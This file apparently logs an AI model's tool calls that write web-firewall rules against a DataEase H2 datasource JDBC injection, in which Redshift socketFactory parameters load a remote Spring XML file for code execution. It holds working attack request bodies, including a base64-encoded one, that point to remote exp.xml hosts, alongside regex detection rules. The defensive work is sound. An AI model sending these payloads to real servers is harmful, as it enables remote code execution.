@@ -1,0 +1,371 @@
+{
+ "request_sha256": "8e3dab812c2d18026e581549036316dba57632803f1daa729eb2f5af49efe51f",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "An attacker can configure an H2 datasource with a JDBC URL that uses the Amazon Redshift driver (com.amazon.redshift.jdbc42.Driver) and leverages socketFactory/socketFactoryArg parameters to load a remote Spring XML configuration (FileSystemXmlApplicationContext or ClassPathXmlApplicationContext), achieving remote code execution.",
+          "invariant": "The H2 datasource type must only accept JDBC URLs that start with 'jdbc:h2'. Any other JDBC URL prefix (including jdbc:redshift://, jdbc:mysql://, etc.) must be rejected.",
+          "attacker_inputs": "The attacker sends a request to create or update a datasource of type 'h2' with a crafted configuration containing: driver=com.amazon.redshift.jdbc42.Driver, jdbcUrl=jdbc:redshift://... with socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext and socketFactoryArg=http://attacker.com/exp.xml. The code reads these from the datasource configuration JSON (fields: driver, jdbcUrl, urlType, extraParams, etc.) in the H2.java getJdbc() method.",
+          "legitimate_traffic": "Authenticated Dataease users creating or updating legitimate H2 datasources with JDBC URLs starting with 'jdbc:h2:' (e.g., jdbc:h2:mem:test, jdbc:h2:file:/data/mydb, jdbc:h2:tcp://localhost:9092/mydb). These requests are made by logged-in users via the datasource management API.",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The fix in H2.java adds a validation that the JDBC URL must start with 'jdbc:h2'. The vulnerability allows an attacker to bypass the H2 datasource type check by providing a Redshift JDBC URL with malicious socketFactory parameters that trigger Spring XML context loading for RCE. This rule blocks any datasource creation/update request where the type is 'h2' but the jdbcUrl field does not start with 'jdbc:h2'.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "streq",
+             "value": "h2"
+            },
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "^(?!jdbc:h2)",
+             "negate": false,
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "The vulnerability can also be exploited via the 'jdbc' field (which is used in the getJdbc() method) or 'configuration' field (base64-encoded JSON). This rule catches the same bypass when the JDBC URL is provided in the 'jdbc' field instead of 'jdbcUrl'.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "streq",
+             "value": "h2"
+            },
+            {
+             "target": "ARGS:jdbc",
+             "operator": "rx",
+             "value": "^(?!jdbc:h2)",
+             "negate": false,
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "The configuration field may contain a base64-encoded JSON with the malicious JDBC URL. This rule detects base64-encoded payloads that decode to a non-H2 JDBC URL for an H2 datasource type.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "streq",
+             "value": "h2"
+            },
+            {
+             "target": "ARGS:configuration",
+             "operator": "rx",
+             "value": "jdbc:(?!h2)",
+             "negate": false,
+             "transforms": [
+              "base64Decode",
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"driver\":\"com.amazon.redshift.jdbc42.Driver\",\"jdbcUrl\":\"jdbc:redshift://127.0.0.1:6666/testdb;socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext;socketFactoryArg=http://127.0.0.1:5525/exp.xml\",\"urlType\":\"jdbcUrl\",\"extraParams\":\"\",\"username\":\"\",\"password\":\"\",\"host\":\"\",\"authMethod\":\"\",\"port\":0}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"jdbc\":\"jdbc:redshift://127.0.0.1:5432/test/?socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext&socketFactoryArg=http://172.16.76.225:5525/exp.xml\",\"driver\":\"com.amazon.redshift.jdbc42.Driver\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":\"eyJ0eXBlIjoiaDIiLCJqZGJjVXJsIjoiamRiYzpyZWRzaGlmdDovLzEyNy4wLjAuMTo2NjY2L3Rlc3RkYjtzb2NrZXRGYWN0b3J5PW9yZy5zcHJpbmdmcmFtZXdvcmsuY29udGV4dC5zdXBwb3J0LkZpbGVTeXN0ZW1YbWxBcHBsaWNhdGlvbkNvbnRleHQ7c29ja2V0RmFjdG9yeUFyZz1odHRwOi8vMTI3LjAuMC4xOjU1MjUvZXhwLnhtbCJ9\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"jdbcUrl\":\"jdbc:h2:mem:testdb\",\"driver\":\"org.h2.Driver\",\"username\":\"sa\",\"password\":\"\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"jdbcUrl\":\"jdbc:h2:file:/data/mydb\",\"driver\":\"org.h2.Driver\",\"username\":\"sa\",\"password\":\"secret\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"jdbcUrl\":\"jdbc:h2:tcp://localhost:9092/mydb\",\"driver\":\"org.h2.Driver\",\"username\":\"user\",\"password\":\"pass\"}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasource/123",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"jdbcUrl\":\"jdbc:h2:mem:updatedb\",\"driver\":\"org.h2.Driver\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"mysql\",\"jdbcUrl\":\"jdbc:mysql://localhost:3306/mydb\",\"driver\":\"com.mysql.cj.jdbc.Driver\",\"username\":\"root\",\"password\":\"pass\"}"
+          }
+         ]
+        },
+        "id": "call-ac712a14-c9d7-45a2-825d-ddb67bb3b005"
+       }
+      },
+      {
+       "functionCall": {
+        "name": "submit_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "An attacker can configure an H2 datasource with a JDBC URL that uses the Amazon Redshift driver (com.amazon.redshift.jdbc42.Driver) and leverages socketFactory/socketFactoryArg parameters to load a remote Spring XML configuration (FileSystemXmlApplicationContext or ClassPathXmlApplicationContext), achieving remote code execution.",
+          "invariant": "The H2 datasource type must only accept JDBC URLs that start with 'jdbc:h2'. Any other JDBC URL prefix (including jdbc:redshift://, jdbc:mysql://, etc.) must be rejected.",
+          "attacker_inputs": "The attacker sends a request to create or update a datasource of type 'h2' with a crafted configuration containing: driver=com.amazon.redshift.jdbc42.Driver, jdbcUrl=jdbc:redshift://... with socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext and socketFactoryArg=http://attacker.com/exp.xml. The code reads these from the datasource configuration JSON (fields: driver, jdbcUrl, urlType, extraParams, etc.) in the H2.java getJdbc() method.",
+          "legitimate_traffic": "Authenticated Dataease users creating or updating legitimate H2 datasources with JDBC URLs starting with 'jdbc:h2:' (e.g., jdbc:h2:mem:test, jdbc:h2:file:/data/mydb, jdbc:h2:tcp://localhost:9092/mydb). These requests are made by logged-in users via the datasource management API.",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The fix in H2.java adds a validation that the JDBC URL must start with 'jdbc:h2'. The vulnerability allows an attacker to bypass the H2 datasource type check by providing a Redshift JDBC URL with malicious socketFactory parameters that trigger Spring XML context loading for RCE. This rule blocks any datasource creation/update request where the type is 'h2' but the jdbcUrl field does not start with 'jdbc:h2'.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "streq",
+             "value": "h2"
+            },
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "^(?!jdbc:h2)",
+             "negate": false,
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "The vulnerability can also be exploited via the 'jdbc' field (which is used in the getJdbc() method) or 'configuration' field (base64-encoded JSON). This rule catches the same bypass when the JDBC URL is provided in the 'jdbc' field instead of 'jdbcUrl'.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "streq",
+             "value": "h2"
+            },
+            {
+             "target": "ARGS:jdbc",
+             "operator": "rx",
+             "value": "^(?!jdbc:h2)",
+             "negate": false,
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "The configuration field may contain a base64-encoded JSON with the malicious JDBC URL. This rule detects base64-encoded payloads that decode to a non-H2 JDBC URL for an H2 datasource type.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "streq",
+             "value": "h2"
+            },
+            {
+             "target": "ARGS:configuration",
+             "operator": "rx",
+             "value": "jdbc:(?!h2)",
+             "negate": false,
+             "transforms": [
+              "base64Decode",
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ]
+        },
+        "id": "call-c45854bd-485d-4a18-9640-5f84ff5dc999"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 14591,
+   "candidatesTokenCount": 2933,
+   "thoughtsTokenCount": 28
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
